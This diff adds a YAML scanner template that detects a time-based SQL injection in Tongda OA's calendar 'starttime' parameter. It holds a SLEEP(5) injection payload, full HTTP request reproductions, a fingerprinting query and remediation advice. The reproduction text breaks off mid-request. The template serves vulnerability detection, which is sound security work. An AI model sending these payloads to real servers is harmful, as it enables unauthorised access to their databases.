@@ -1,0 +1,110 @@
+Id:
+VulnIde: 'vuln-Tss-0381-3'
+Name: '通达OA starttime存在后台SQL注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/general/appbuilder/web/calendar/calendarlist/getcallist'
+    Headers: |-
+      Cookie: {cookie}
+      X-WVS-ID: Acunetix-Autologin/65535
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+    PostData: |-
+      starttime=1' AND (SELECT 4569 FROM (SELECT(1))iGDG) AND 'Mnbs'='Mnbs&endtime=1598918400&view=month&condition=1
+    Remark: '第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时'
+  - Method: POST
+    Url: '/general/appbuilder/web/calendar/calendarlist/getcallist'
+    Headers: |-
+      Cookie: {cookie}
+      X-WVS-ID: Acunetix-Autologin/65535
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+    PostData: |-
+      starttime=1' AND (SELECT 4569 FROM (SELECT(SLEEP(5)))iGDG) AND 'Mnbs'='Mnbs&endtime=1598918400&view=month&condition=1
+    Remark: '第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定'
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ''
+    BaselineIndex: 0
+    DeltaMs: 6000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.1'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】一、漏洞简介
+
+  通达OA（Office Anywhere网络智能办公系统）是由北京通达信科科技有限公司自主研发的协同办公自动化软件，是与中国企业管理实践相结合形成的综合管理办公平台。通达OA为各行业不同规模的众多用户提供信息化管理能力，包括流程审批、行政办公、日常事务、数据统计分析、即时通讯、移动办公等，帮助广大用户降低沟通和管理成本，提升生产和决策效率。通达OA starttime存在后台SQL注入漏洞,攻击者通过漏洞可以获取数据库信息。
+
+  二、影响版本
+
+  通达OAV11.2-通达OAV11.5
+
+  三、资产测绘
+
+  hunter
+
+  app.name="通达 OA"
+
+  特征
+
+
+
+
+
+  四、漏洞复现
+
+  利用条件：可登录系统的账户，普通权限即可
+
+
+
+
+
+  登陆后台使用获取到的cookie进行测试
+
+
+  POST /general/appbuilder/web/calendar/calendarlist/getcallist HTTP/1.1
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/79.0.3945.117 Safari/537.36
+  Cookie: {cookie}
+  Connection: keep-alive
+  Host: {hostname}
+  Pragma: no-cache
+  X-Requested-With: XMLHttpRequest
+  Content-Length: 154
+  X-WVS-ID: Acunetix-Autologin/65535
+  Cache-Control: no-cache
+  Accept: */*
+  Accept-Language: en-US,en;q=0.9
+  Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+
+  starttime=1' AND (SELECT 4569 FROM (SELECT(SLEEP(5)))iGDG) AND 'Mnbs'='Mnbs&endtime=1598918400&view=month&condition=1
+
+
+
+
+
+  sqlmap
+
+
+  POST /general/appbuilder/web/calendar/calendarlist/getcallist HTTP/1.1
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/79.0.3945.117 Safari/537.36
+  Cookie: {cookie}
+  【判定依据（耗时基线）】第二步带延时 payload（`SLEEP(5)`），耗时 ≥ 第一步基线耗时 + 6000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+  【已知边界】目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+  【语料来源】xsssql（xsssql/aid-5352）
+Solution: |-
+  使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 2
+Hash: ""
